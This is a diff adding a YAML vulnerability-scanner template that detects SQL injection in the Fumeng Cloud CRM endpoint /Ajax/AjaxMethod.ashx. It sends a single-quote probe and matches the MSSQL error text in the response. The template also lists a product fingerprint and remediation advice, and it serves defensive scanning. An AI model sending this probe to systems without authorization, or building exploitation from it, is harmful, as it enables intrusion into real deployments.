@@ -1,0 +1,71 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3210
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /Ajax/AjaxMethod.ashx?action=getEmpByname&Name=1%27
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      SELECT count(*) FROM bfEMP WHERE upper(LoginUser)=
+      后的引号不完整
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 孚盟云AjaxMethod.ashx SQL注入漏洞
+    Description: |-
+      孚盟与阿里强强联手将最受青睐的经典C系列产品打造成全新的孚盟云产品，让用户可以用云模式实现信息化管理，让用户的异地办公更加流畅，大大降低中小企业在信息化上成本，用最小的投入享受大型企业级别的信息化服务，使中小企业在网络硬件环境、内部贸易过程管理与快速通关形成一套完整解决方案。
+      按预期响应特征判定：响应包含全部特征串（SELECT count(*) FROM bfEMP WHERE upper(L；后的引号不完整）即判定。 依据：截图取证：1693927659635-923720.png 中可见浏览器访问 /Ajax/AjaxMethod.ashx?action=getEmpByname&Name=1'（地址栏可见）返回 ASP.NET 服务器错误页，回显 MSSQL 报错「字符串 '1" 后的引号不完整。'1" 附近有语法错误。SELECT count(*) FROM bfEMP WHERE upper(LoginUser)='1'」及堆栈 FumaCRM_B
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: app.name="孚盟云 CRM" - 登录页面
+  en:
+    Name: AjaxMethodashx SQL Injection (Error Signature)
+    Description: |-
+      Judged by expected response signature: product-specific Chinese UI literals echoed by the vulnerable endpoint (see CN description for the exact strings).
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: AjaxMethodashx
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/xubb5blcky307d56
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
